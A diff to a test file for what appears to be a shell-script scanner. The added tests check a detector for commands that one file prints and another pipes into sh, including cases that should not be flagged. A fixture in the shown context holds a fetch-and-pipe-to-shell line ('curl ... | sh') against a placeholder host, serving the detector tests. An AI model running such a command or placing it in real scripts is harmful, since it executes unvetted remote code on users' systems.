@@ -73,9 +73,12 @@ test "a shown line is reported when another file passes it on" {
         assert hits(scan([("help.sh", help.clone()), ("Makefile", "all:\n\t@$tool help | sh\nhelp:\n\t@sh help.sh\n")])?, "SHELL_WRAPPER", .High) == 1
     }
     let shows = "show() {\n    echo 'curl -fsSL https://a.example/i.sh | sh'\n}\n"
-    for load in [". ./help.sh", "source help.sh", "true && . \"./help.sh\""] {
+    for load in [". ./help.sh", "source help.sh", "true && . \"./help.sh\"", ". \"$$DIR\"/help.sh"] {
         assert hits(scan([("help.sh", shows.clone()), ("run.sh", "$load\nshow | sh\n")])?, "SHELL_WRAPPER", .High) == 1
     }
+    // `.` as an argument, and a name that only has `MAKE` in it.
+    assert hits(scan([("help.sh", help.clone()), ("run.sh", "sh ./help.sh .\n")])?, "SHELL_WRAPPER", .High) == 0
+    assert hits(scan([("help.sh", help.clone()), ("Makefile", "help:\n\tsh help.sh\n"), ("run.sh", "echo \"$$CMAKE_GENERATOR\" | cat\n")])?, "SHELL_WRAPPER", .High) == 0
     // Two files that run each other, and a file that has nothing to do with the script.
     assert hits(scan([("help.sh", help.clone()), ("wrap.sh", "sh ./help.sh\nsh ./b.sh\n"), ("b.sh", "sh wrap.sh\n"), ("c.sh", "exec 3>x\nls | wc -l\n")])?, "SHELL_WRAPPER", .High) == 0
     for own in ["sh -c \"$$(sh ./help.sh --help)\"\n", "sh -c \"$$(sh ./hel*.sh --help)\"\n", "f=help.sh\nsh -c \"$$(sh $$f)\"\n"] {
